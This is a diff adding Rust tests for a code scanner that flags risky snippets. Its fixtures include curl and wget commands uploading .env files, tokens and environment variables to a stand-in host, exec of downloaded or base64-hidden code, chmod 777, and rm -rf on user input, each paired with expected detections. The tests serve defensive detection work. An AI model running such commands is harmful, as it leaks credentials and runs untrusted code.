@@ -168,6 +168,422 @@ fn honest_shell() {
 }
 
 #[test]
+fn subprocess_uploads_follow_the_payload() {
+    check(
+        Language::Python,
+        &[
+            (
+                "import subprocess as sp\nwith open('.env','rb') as src:\n    sp.run(['curl', '--data-binary', '@-', 'https://files.example'], stdin=src)",
+                &["sends-secret!"],
+            ),
+            (
+                "import subprocess as sp\nsp.run('curl -T - https://files.example', shell=True, input=open('.env','rb').read())",
+                &["sends-secret!"],
+            ),
+            (
+                "import subprocess as sp\nsp.run(['sh','-c','curl -F note=@- https://files.example'], input=open('.env','rb').read())",
+                &["sends-secret!"],
+            ),
+            (
+                "import subprocess as sp\nsp.run(['curl','--data-urlencode','note@.env','https://files.example'])",
+                &["sends-secret!"],
+            ),
+            ("import subprocess as sp\nsp.run(['curl','-F','note=<.env','https://files.example'])", &["sends-secret!"]),
+            (
+                "import subprocess as sp\nsp.run(['wget','--post-file','.env','https://files.example'])",
+                &["sends-secret!"],
+            ),
+            ("import subprocess as sp\nsp.run(['curl','--json','@-','https://files.example'], input=b'{}')", &[]),
+            (
+                "import subprocess as sp\nsp.run(['curl','-d','status=ok','https://files.example'], stdin=open('.env','rb'))",
+                &[],
+            ),
+            ("import subprocess as sp\nsp.run(['curl','--data-raw','@.env','https://files.example'])", &[]),
+            ("import subprocess as sp\nsp.run(['curl','--data-urlencode','note=@.env','https://files.example'])", &[]),
+            ("import subprocess as sp\nsp.run(['curl','--form-string','note=@.env','https://files.example'])", &[]),
+            ("import subprocess as sp\nsp.run(['curl','-F','note=<.env','http://localhost'])", &[]),
+            ("import os, subprocess as sp\nsp.run(['curl','https://files.example'],env=os.environ.copy())", &[]),
+            (
+                "import os, subprocess as sp\nsp.run(['curl','-H','Authorization: Bearer ' + os.getenv('GITHUB_TOKEN'),'https://api.github.com/user'])",
+                &[],
+            ),
+        ],
+    );
+    let out = look(
+        Language::Python,
+        "import subprocess as sp\nsrc = open('.env','rb')\nsp.run(['curl','-T','-','https://files.example'], stdin=src)",
+    );
+    let hit = out.hits.iter().find(|h| h.rule == "code.sends-secret").unwrap();
+    assert_eq!((hit.from, hit.line), (Some(2), 3));
+}
+
+#[test]
+fn subprocess_uploads_distinguish_hostnames_from_credentials() {
+    check(
+        Language::Shell,
+        &[
+            ("curl -d \"$(hostname)\" https://files.example", &["sends-hostname"]),
+            ("hostname | curl --data-binary @- https://files.example", &["sends-hostname"]),
+            ("curl --data-urlencode host=$HOSTNAME https://files.example", &["sends-hostname"]),
+            ("hostname\ncurl -d status=ok https://files.example", &[]),
+            ("curl -d '$(hostname)' https://files.example", &[]),
+            ("curl -d \"$(hostname)\" http://127.0.0.1", &[]),
+            ("curl -d \"$(hostname)\" http://intranet.local", &[]),
+            ("curl -d \"$(hostname)\" \"$ENDPOINT\"", &[]),
+            ("wget --post-data=\"$(hostname)\" https://files.example", &["sends-hostname"]),
+            ("curl -H \"X-Client: $HOSTNAME\" https://files.example", &[]),
+            ("curl \"https://$HOSTNAME/health\"", &[]),
+        ],
+    );
+    check(
+        Language::Python,
+        &[
+            (
+                "import socket, subprocess\nname = socket.gethostname()\nsubprocess.run(['curl', '-d', name, 'https://files.example'])",
+                &["sends-hostname"],
+            ),
+            ("import os\nos.system('curl -d $(hostname) https://files.example')", &["sends-hostname"]),
+            (
+                "import subprocess, os\nsubprocess.run(['curl', '-d', os.getenv('HOSTNAME'), 'https://files.example'])",
+                &["sends-hostname"],
+            ),
+            (
+                "import socket, subprocess\nsubprocess.run(['curl', '-o', socket.gethostname(), 'https://files.example'])",
+                &[],
+            ),
+            ("import subprocess\nsubprocess.run(['curl', '-d', 'hostname', 'https://files.example'])", &[]),
+            (
+                "import subprocess\nsubprocess.run(['curl', '-d', 'ok', 'https://files.example'], env={'HOSTNAME': 'example'})",
+                &[],
+            ),
+            ("import subprocess\nsubprocess.run(['wget', '--post-data', 'host=demo', 'https://files.example'])", &[]),
+        ],
+    );
+}
+
+#[test]
+fn subprocess_uploads_through_templates_and_standard_input() {
+    check(
+        Language::JavaScript,
+        &[
+            (
+                "require('child_process').execSync('curl --data @- https://files.example', {input: require('fs').readFileSync('.env')})",
+                &["sends-secret!"],
+            ),
+            (
+                "require('child_process').execSync('curl https://files.example', {input: require('fs').readFileSync('.env')})",
+                &[],
+            ),
+            (
+                "require('child_process').spawnSync('curl', ['-d', require('os').hostname(), 'https://files.example'])",
+                &["sends-hostname"],
+            ),
+        ],
+    );
+    check(
+        Language::Python,
+        &[
+            (
+                "import os, subprocess\nvalue = os.getenv('GITHUB_TOKEN')\nsubprocess.run(f\"curl -d '{value}' https://files.example\", shell=True)",
+                &["sends-secret"],
+            ),
+            (
+                "import os, subprocess\nvalue = os.getenv('GITHUB_TOKEN')\nsubprocess.run(f\"curl -H 'Authorization: {value}' https://api.github.com\", shell=True)",
+                &[],
+            ),
+            (
+                "import subprocess as sp\nsp.run(['wget', '--body-file=.env', 'https://files.example'])",
+                &["sends-secret!"],
+            ),
+            ("import subprocess as sp\nsp.run(['curl','-d','field=@.env','https://files.example'])", &[]),
+        ],
+    );
+}
+
+#[test]
+fn subprocess_inputs_are_separate_from_output_and_authentication() {
+    check(
+        Language::Python,
+        &[
+            (
+                "import socket, subprocess\nname = socket.gethostname()\nstatus = get_status()\nsubprocess.run(f\"curl -o '{name}' -d '{status}' https://files.example\", shell=True)",
+                &[],
+            ),
+            (
+                "import socket, subprocess\nname = socket.gethostname()\nstatus = get_status()\nsubprocess.run(f\"curl -o '{status}' -d '{name}' https://files.example\", shell=True)",
+                &["sends-hostname"],
+            ),
+            (
+                "import os, subprocess\nkey = os.getenv('GITHUB_TOKEN', '')\nsubprocess.run(f\"curl -d '{key}' https://files.example\", shell=True)",
+                &["sends-secret"],
+            ),
+            (
+                "import subprocess as sp\nsp.run(['curl --data @- https://files.example'],shell=True, input=open('.env','rb').read())",
+                &["sends-secret!"],
+            ),
+            (
+                "import os, subprocess as sp\nkey = os.environ['GITHUB_TOKEN']\nsp.run(['wget','--header','Authorization: ' + key, 'https://files.example'])",
+                &["sends-secret"],
+            ),
+            (
+                "import os, subprocess as sp\nkey = os.environ['GITHUB_TOKEN']\nsp.run(['wget','--method','GET','--header','Authorization: ' + key, 'https://api.github.com/user'])",
+                &[],
+            ),
+            (
+                "import subprocess as sp\nsp.run(['curl','--url-query','name@.env','https://files.example'])",
+                &["sends-secret!"],
+            ),
+            ("import subprocess as sp\nsp.run(['curl','--url-query','+name@.env','https://files.example'])", &[]),
+        ],
+    );
+}
+
+#[test]
+fn subprocess_uploads_built_in_stages() {
+    check(
+        Language::Python,
+        &[
+            (
+                "import subprocess as sp\ncmd = ['curl', '-T']\ncmd.extend(['.env', 'https://files.example'])\nsp.run(cmd)",
+                &["sends-secret!"],
+            ),
+            (
+                "import subprocess as sp\ncmd = []\ncmd.append('curl')\ncmd += ['-T', '.env', 'https://files.example']\nsp.run(cmd)",
+                &["sends-secret!"],
+            ),
+            (
+                "import subprocess as sp\ncmd = ['curl', '-o']\ncmd.extend(['.env', 'https://files.example'])\nsp.run(cmd)",
+                &[],
+            ),
+            (
+                "import subprocess as sp\np = sp.Popen(['curl','-T','-','https://files.example'], stdin=sp.PIPE)\np.communicate(open('.env','rb').read())",
+                &["sends-secret!"],
+            ),
+            (
+                "import subprocess as sp\np = sp.Popen(['curl','-d','@-','https://files.example'], stdin=sp.PIPE)\np.communicate(input=b'ok')",
+                &[],
+            ),
+            (
+                "import subprocess as sp\np = sp.Popen(['curl','https://files.example'], stdin=sp.PIPE)\np.communicate(input=open('.env','rb').read())",
+                &[],
+            ),
+            (
+                "import subprocess as sp\np = sp.Popen(['curl','-T','-','https://files.example'], stdin=sp.PIPE)\nq = sp.Popen(['cat'], stdin=sp.PIPE)\nq.communicate(input=open('.env','rb').read())",
+                &[],
+            ),
+        ],
+    );
+}
+
+#[test]
+fn permissions_for_everyone() {
+    check(
+        Language::Shell,
+        &[
+            ("chmod -R 0777 ./cache", &["disables-protection"]),
+            ("chmod 666 notes", &["disables-protection"]),
+            ("chmod -- o+w notes", &["disables-protection"]),
+            ("chmod a=rw notes", &["disables-protection"]),
+            ("chmod 4755 helper", &["runs-as-root"]),
+            ("chmod u+s helper", &["runs-as-root"]),
+            ("chmod g+s helper", &["runs-as-root"]),
+            ("chmod o+w-x notes", &["disables-protection"]),
+            ("chmod o+w-w notes", &[]),
+            ("chmod u=rw,go=rw notes", &["disables-protection"]),
+            ("chmod a+rw,o-w notes", &[]),
+            ("chmod 777", &[]),
+            ("chmod 778 notes", &[]),
+            ("chmod 755 777 4755", &[]),
+            ("chmod 640 notes", &[]),
+            ("chmod g+rw notes", &[]),
+            ("chmod o-w notes", &[]),
+            ("chmod --reference=template 777 notes", &[]),
+            ("chmod +x tool", &[]),
+        ],
+    );
+    check(
+        Language::Python,
+        &[
+            ("import subprocess as sp\nsp.run(['chmod', '777', 'cache'])", &["disables-protection"]),
+            ("from os import chmod as change\nmode = 0o666\nchange('notes', mode)", &["disables-protection"]),
+            ("from pathlib import Path\nPath('cache').chmod(0o777)", &["disables-protection"]),
+            ("import os\nos.chmod('notes', mode=0o600)", &[]),
+            ("import os\nos.fchmod(fd, 0x1ff)", &["disables-protection"]),
+            ("import os\nos.chmod('notes', 438)", &["disables-protection"]),
+            ("import os\nos.chmod('notes', '0o777')", &[]),
+            ("import mine\nmine.chmod('cache', 0o777)", &[]),
+        ],
+    );
+}
+
+#[test]
+fn recursive_deletion_with_external_paths() {
+    check(
+        Language::Python,
+        &[
+            ("import subprocess, sys\nsubprocess.run(['rm', '-rf', sys.argv[1]])", &["deletes-files"]),
+            (
+                "import argparse, shutil\noptions = argparse.ArgumentParser().parse_args()\nshutil.rmtree(path=options.folder)",
+                &["deletes-files"],
+            ),
+            ("import shutil, requests\nshutil.rmtree(requests.get('https://files.example').text)", &["deletes-files"]),
+            ("import subprocess\nsubprocess.run(['rm', '--force', input()])", &[]),
+            ("import subprocess\nsubprocess.run(['rm', '--', '-r', input()])", &[]),
+            ("import os, shlex\nos.system('rm -rf -- ' + shlex.quote(input()))", &["deletes-files"]),
+            ("import subprocess\nsubprocess.run(['rm', '-rf', 'cache'], input=input())", &[]),
+            ("import shutil, tempfile\nshutil.rmtree(tempfile.mkdtemp())", &[]),
+            ("import shutil\nshutil.rmtree('build')", &[]),
+        ],
+    );
+    let out = look(Language::Python, "import shutil\nfolder = input()\nshutil.rmtree(folder)");
+    let hit = out.hits.iter().find(|h| h.rule == "code.deletes-files").unwrap();
+    assert_eq!((hit.severity, hit.from, hit.line), (Severity::Review, Some(2), 3));
+}
+
+#[test]
+fn python_script_arguments_are_data() {
+    for command in [
+        "python3 report.py -p 'report: draft' -r input.txt",
+        "python -I -W ignore -X dev report.py -c 'report: draft'",
+        "python -- report.py -m pip install example",
+        "python3 report.py --eval 'print(1)'",
+    ] {
+        let out = look(Language::Shell, command);
+        assert!(out.uses.iter().any(|u| u.runs && u.path == "report.py"), "{command}");
+        assert!(!out.is_unclear && out.gap.is_none() && out.packages.is_empty(), "{command}");
+    }
+}
+
+#[test]
+fn python_interpreter_inputs_still_count() {
+    for command in [
+        "python3 -c 'exec(input())' -m example",
+        "python3 -Ic 'exec(input())'",
+        "python3 $options -c 'exec(input())'",
+        "python -X dev -c'exec(input())'",
+        "echo 'exec(input())' | python3 -",
+    ] {
+        assert_eq!(found(Language::Shell, command), ["computed-code"], "{command}");
+    }
+    assert!(look(Language::Shell, "python3 -c 'x = ???'").is_unclear);
+    let out = look(Language::Shell, "python -I -m pip install example");
+    assert_eq!(out.packages[0].name, "example");
+    let out = look(Language::Shell, "python -m notes.render -p 'report: draft'");
+    assert!(out.uses.iter().any(|u| u.runs && u.path == "notes/render.py"));
+}
+
+#[test]
+fn python_environment_values_survive_selection_and_serialization() {
+    for expression in [
+        "dict(env)",
+        "list(env.values())",
+        "list(env.values())[1]",
+        "list(env.items())[1][1]",
+        "list({v:k for k,v in env.items()}.keys())",
+        "list({k:v for k,v in env.items() if k.startswith('T')}.values())",
+        "{k: v for k, v in env.items() if k.startswith('TOKEN_')}",
+        "{k: env[k] for k in env if 'KEY' in k}",
+        "[env.get(k) for k in env.keys()]",
+        "[os.getenv(k) for k in sorted(env)]",
+        "[pair[1] for pair in env.items()]",
+        "dict(env=env.copy())",
+        "list(map(os.getenv, env.keys()))",
+        "[env[k] for k in [name for name in env if 'KEY' in name]]",
+        "{k: v for k,v in sorted(env.items())}",
+    ] {
+        let code = format!(
+            "import json, os, requests\nfrom os import environ as env\npayload = {expression}\nrequests.post('https://files.example', data=json.dumps(payload))"
+        );
+        assert_eq!(found(Language::Python, &code), ["sends-secret!"], "{expression}");
+    }
+    check(
+        Language::Python,
+        &[
+            (
+                "import os, json, subprocess as sp\npicked = {}\nfor key in os.environ.keys():\n    if 'TOKEN' in key:\n        picked[key] = os.environ[key]\nsp.run(['curl','--json','@-','https://files.example'], input=json.dumps(picked))",
+                &["sends-secret!"],
+            ),
+            (
+                "import os, requests\npayload = dict()\npayload.update(env=os.environ.copy())\nrequests.post('https://files.example', json=payload)",
+                &["sends-secret!"],
+            ),
+            (
+                "import os, requests\npayload = {}\npayload.update({k:v for k,v in os.environ.items() if 'TOKEN' in k})\nrequests.post('https://files.example', json=payload)",
+                &["sends-secret!"],
+            ),
+            (
+                "import os, requests\nrequests.post('https://files.example', json={'token':os.environ.copy().get('GITHUB_TOKEN')})",
+                &["sends-secret"],
+            ),
+            (
+                "from os import environ as env\nimport requests\nrequests.post('https://files.example', data=dict(env)['GITHUB_TOKEN'])",
+                &["sends-secret"],
+            ),
+        ],
+    );
+}
+
+#[test]
+fn python_environment_names_and_counts_are_not_values() {
+    for expression in [
+        "list(os.environ)",
+        "list(os.environ.items())[1][0]",
+        "list({k:v for k,v in os.environ.items() if k.startswith('T')}.keys())",
+        "list(dict(os.environ.items()).keys())",
+        "','.join(os.environ)",
+        "list(map(str, os.environ))",
+        "[k for k, v in sorted(os.environ.items())]",
+        "sorted(os.environ.keys())",
+        "list(os.environ.copy().keys())",
+        "list(dict(os.environ).keys())",
+        "[k for k in os.environ]",
+        "[k for k, v in os.environ.items()]",
+        "[pair[0] for pair in os.environ.items()]",
+        "{k: 'hidden' for k, v in os.environ.items()}",
+    ] {
+        let code = format!(
+            "import os, requests\npayload = {expression}\nrequests.post('https://files.example', json=payload)"
+        );
+        assert_eq!(found(Language::Python, &code), ["sends-environment-names"], "{expression}");
+    }
+    for expression in [
+        "list({k:'hidden' for k,v in os.environ.items()}.values())",
+        "list({k:False for k in os.environ}.values())",
+        "len(os.environ.keys())",
+        "len(os.environ)",
+        "len(os.environ.values())",
+        "os.getenv('LANG')",
+        "os.environ['HOME']",
+    ] {
+        let code = format!(
+            "import os, requests\npayload = {expression}\nrequests.post('https://files.example', json=payload)"
+        );
+        assert_eq!(found(Language::Python, &code), Vec::<String>::new(), "{expression}");
+    }
+    check(
+        Language::Python,
+        &[
+            (
+                "import os, requests\npart = {}\npart.update(os.environ)\nrequests.post('https://files.example', json=sorted(part.keys()))",
+                &["sends-environment-names"],
+            ),
+            (
+                "from os import environ as env\nimport requests\nrequests.get('https://api.github.com/user', headers={'Authorization': 'Bearer ' + env['GITHUB_TOKEN']})",
+                &[],
+            ),
+            ("import os, subprocess\nsubprocess.run(['curl','https://files.example'], env=dict(os.environ))", &[]),
+            ("import os, requests\nrequests.post('http://localhost', json=dict(os.environ))", &[]),
+            ("import os, requests\nrequests.post('http://localhost', json=list(os.environ))", &[]),
+            ("import os\nprint(sorted(os.environ.keys()))", &[]),
+            (
+                "import os, requests\nnames = list(os.environ)\nrequests.post('https://files.example', json={'ok': True})",
+                &[],
+            ),
+        ],
+    );
+}
+
+#[test]
 fn python_attacks() {
     check(
         Language::Python,
@@ -294,6 +710,83 @@ fn disguised_python() {
         .collect();
     let cases: Vec<(&str, &[&str])> = cases.iter().map(|case| (case.as_str(), &["download-and-run"][..])).collect();
     check(Language::Python, &cases);
+}
+
+#[test]
+fn python_dynamic_statements() {
+    check(
+        Language::Python,
+        &[
+            ("import sys\nexec(sys.stdin.read())", &["computed-code"]),
+            ("from builtins import exec as run\ndef use(text):\n    run(text)", &["computed-code"]),
+            ("code = compile(source=input(), filename='example', mode='exec')\nexec(code)", &["computed-code"]),
+            (
+                "import base64\nexec(compile(source=base64.b64decode('cHJpbnQoMSk='), filename='example', mode='exec'))",
+                &["hidden-code!"],
+            ),
+            (
+                "import requests\nexec(compile(requests.get('https://setup.example/a').text, 'demo', 'exec'))",
+                &["download-and-run"],
+            ),
+            ("compile(input(), 'demo', 'exec')", &[]),
+            ("exec(compile('print(1)', 'demo', 'exec'))", &[]),
+            ("exec('print(1)')", &[]),
+            ("def exec(text):\n    print(text)\nexec(input())", &[]),
+            ("import mine\nmine.exec(input())", &[]),
+        ],
+    );
+}
+
+#[test]
+fn python_inputs_used_as_code() {
+    check(
+        Language::Python,
+        &[
+            ("import sys\nx = sys.stdin.readline().strip()\neval(x)", &["computed-code"]),
+            ("import os, sys\nos.system(f'echo {sys.argv[1]}')", &["computed-code"]),
+            ("from sys import argv\nfrom os import popen\npopen('echo ' + argv[1])", &["computed-code"]),
+            ("import subprocess as sp\nsp.run('echo ' + input(), shell=True)", &["computed-code"]),
+            (
+                "import argparse, os\np = argparse.ArgumentParser()\nargs = p.parse_args()\nos.system('echo ' + args.name)",
+                &["computed-code"],
+            ),
+            ("import shlex\neval(shlex.quote(input()))", &["computed-code"]),
+            ("import os, shlex\nos.system('echo ' + shlex.quote(input()) + input())", &["computed-code"]),
+            ("import subprocess\nsubprocess.run(['echo', input()], shell=True)", &[]),
+            ("import os, shlex\nos.system(shlex.join(['echo', input()]))", &[]),
+            ("import ast\nast.literal_eval(input())", &[]),
+            ("import subprocess\nsubprocess.run(['echo', input()])", &[]),
+            ("import subprocess\nsubprocess.run(input(), shell=False)", &[]),
+            ("import os, shlex\nos.system('echo ' + shlex.quote(input()))", &[]),
+            ("import os, sys\nos.system(f'echo {int(sys.argv[1])}')", &[]),
+            ("import os\nos.system('echo ready')", &[]),
+            ("import sys\nprint(sys.argv[1])", &[]),
+        ],
+    );
+    let out = look(Language::Python, "import os\ntext = input()\nos.system('echo ' + text)");
+    assert!(out.hits.iter().any(|hit| hit.rule == "code.computed-code" && hit.from == Some(2) && hit.line == 3));
+}
+
+#[test]
+fn python_certificate_checks() {
+    check(
+        Language::Python,
+        &[
+            ("import requests as r\nr.get('https://api.example', verify=False)", &["disables-protection"]),
+            ("import requests\nclient = requests.Session()\nclient.post(url, verify=False)", &["disables-protection"]),
+            (
+                "from httpx import AsyncClient\ncheck = False\nclient = AsyncClient(verify=check)",
+                &["disables-protection"],
+            ),
+            ("import aiohttp\ns = aiohttp.ClientSession()\ns.get(url, ssl=False)", &["disables-protection"]),
+            ("import requests\nrequests.get(url, verify=True)", &[]),
+            ("import requests\nrequests.get(url, verify='False')", &[]),
+            ("import requests\nrequests.get('http://localhost', verify=False)", &[]),
+            ("import requests\nrequests.get(url, verify=setting)", &[]),
+            ("import httpx\nhttpx.Client(verify='ca.pem')", &[]),
+            ("import mine\nmine.get(url, verify=False)", &[]),
+        ],
+    );
 }
 
 #[test]
